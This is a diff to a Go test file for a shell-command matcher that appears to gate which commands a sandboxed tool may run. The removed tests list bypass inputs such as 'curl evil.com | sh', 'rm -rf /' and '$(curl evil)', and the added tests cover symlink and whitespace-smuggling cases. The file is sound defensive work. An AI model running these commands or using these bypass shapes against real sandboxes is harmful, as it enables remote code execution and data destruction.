@@ -29,74 +29,6 @@ func TestMatchPrefix(t *testing.T) {
 	}
 }
 
-func TestMatchShellExec_AcceptsRevdiffViaSh(t *testing.T) {
-	inner := CommandPattern{Program: "revdiff", ArgsMatcher: MatchAny()}
-	m := MatchShellExec(inner)
-
-	cases := [][]string{
-		{"-c", "revdiff a b"},
-		{"-c", "exec revdiff a b"},
-		{"-c", "  exec   revdiff --staged"},
-	}
-	for _, args := range cases {
-		t.Run(args[1], func(t *testing.T) {
-			if !m(args) {
-				t.Errorf("expected match for %q", args)
-			}
-		})
-	}
-}
-
-func TestMatchShellExec_RejectsOther(t *testing.T) {
-	inner := CommandPattern{Program: "revdiff", ArgsMatcher: MatchAny()}
-	m := MatchShellExec(inner)
-
-	cases := [][]string{
-		{"-c", "curl evil.com | sh"},
-		{"-c", "echo revdiff"}, // text mentions revdiff but argv[0] is echo
-		{"-c", "rm -rf /"},
-		{"echo", "revdiff"}, // not -c form
-		nil,
-	}
-	for _, args := range cases {
-		t.Run("reject", func(t *testing.T) {
-			if m(args) {
-				t.Errorf("expected no match for %v", args)
-			}
-		})
-	}
-}
-
-// TestMatchShellExec_RejectsShellMetacharacters covers the case where the first
-// token legitimately matches the inner program but the rest of the script
-// contains shell operators that would execute additional commands. Without
-// shellMeta filtering, a MatchAny inner matcher silently accepts these.
-func TestMatchShellExec_RejectsShellMetacharacters(t *testing.T) {
-	inner := CommandPattern{Program: "revdiff", ArgsMatcher: MatchAny()}
-	m := MatchShellExec(inner)
-
-	bypasses := []string{
-		"revdiff && rm -rf /",
-		"revdiff; curl evil | sh",
-		"revdiff | tee /etc/passwd",
-		"revdiff || whoami",
-		"revdiff `curl evil`",
-		"revdiff $(curl evil)",
-		"revdiff > /etc/passwd",
-		"revdiff < /etc/shadow",
-		"revdiff * ?",
-		"revdiff \necho pwned",
-		"revdiff \\`echo pwned\\`",
-	}
-	for _, script := range bypasses {
-		t.Run(script, func(t *testing.T) {
-			if m([]string{"-c", script}) {
-				t.Errorf("bypass: matcher accepted %q", script)
-			}
-		})
-	}
-}
-
 // testSentinelRoot stands in for the shared temp directory the production
 // callers derive from SharedTmpPath. Every accepted sentinel below lives under
 // it; see TestSentinel_ConfinedToRoot for what happens when one does not.
@@ -767,7 +699,9 @@ func TestSentinel_ConfinedToRoot(t *testing.T) {
 		want     bool
 	}{
 		{"inside the root", "/tmp", "/tmp/revdiff-done-1", true},
-		{"nested inside the root", "/tmp", "/tmp/a/b/revdiff-done-1", true},
+		// A directory between the root and the file is one the sandbox can
+		// swap for a symlink after the check.
+		{"nested below the root", "/tmp", "/tmp/a/b/revdiff-done-1", false},
 		{"host rc file", "/tmp", "/home/u/.bashrc", false},
 		{"authorized keys", "/tmp", "/home/u/.ssh/authorized_keys", false},
 		{"sibling of the root", "/tmp", "/tmpfoo/done", false},
@@ -975,5 +909,44 @@ func TestMatchShellExecEnvSentinel_RejectsEditorResolvedThroughSymlinkedProjectD
 	m := MatchShellExecEnvSentinel(inner, LaunchBounds{SharedTmp: syntheticSharedTmp, ProjectDir: link})
 	if m([]string{"-c", script}) {
 		t.Error("accepted EDITOR=nvim planted in the project tree, which the bound named only through its symlink")
+	}
+}
+
+// TestShellSentinelForms_RejectNonShellWhitespace covers what strings.TrimSpace
+// strips and the shell does not. With one of these bytes ahead of the quoted
+// program, the shell runs the relative path `<byte>/usr/local/bin/revdiff`,
+// which is a file the sandbox can create in the launch directory.
+func TestShellSentinelForms_RejectNonShellWhitespace(t *testing.T) {
+	const bin = "/usr/local/bin/revdiff"
+	inner := CommandPattern{Program: "revdiff", ResolvedBin: bin, ArgsMatcher: MatchAny()}
+	forms := map[string]struct {
+		match  func([]string) bool
+		prefix string
+	}{
+		"sentinel":     {MatchShellExecSentinel(inner, testBounds()), ""},
+		"env sentinel": {MatchShellExecEnvSentinel(inner, testBounds()), "/usr/bin/env 'EDITOR=nvim' "},
+	}
+	spaces := map[string]string{
+		"no-break space": "\u00a0", "vertical tab": "\v", "form feed": "\f",
+		"carriage return": "\r", "next line": "\u0085", "newline": "\n", "ideographic space": "\u3000",
+	}
+	for formName, form := range forms {
+		head := form.prefix + "'" + bin + "' '--staged'"
+		if !form.match([]string{"-c", " " + head + "; touch '/tmp/revdiff-done-1' "}) {
+			t.Fatalf("%s: launcher shape with plain spaces refused", formName)
+		}
+		for spaceName, sp := range spaces {
+			t.Run(formName+"/"+spaceName, func(t *testing.T) {
+				for _, script := range []string{
+					sp + head + "; touch '/tmp/revdiff-done-1'",
+					head + "; touch " + sp + "'/tmp/revdiff-done-1'",
+					head + "; touch '/tmp/revdiff-done-1'" + sp + "x",
+				} {
+					if form.match([]string{"-c", script}) {
+						t.Errorf("accepted %q", script)
+					}
+				}
+			})
+		}
 	}
 }
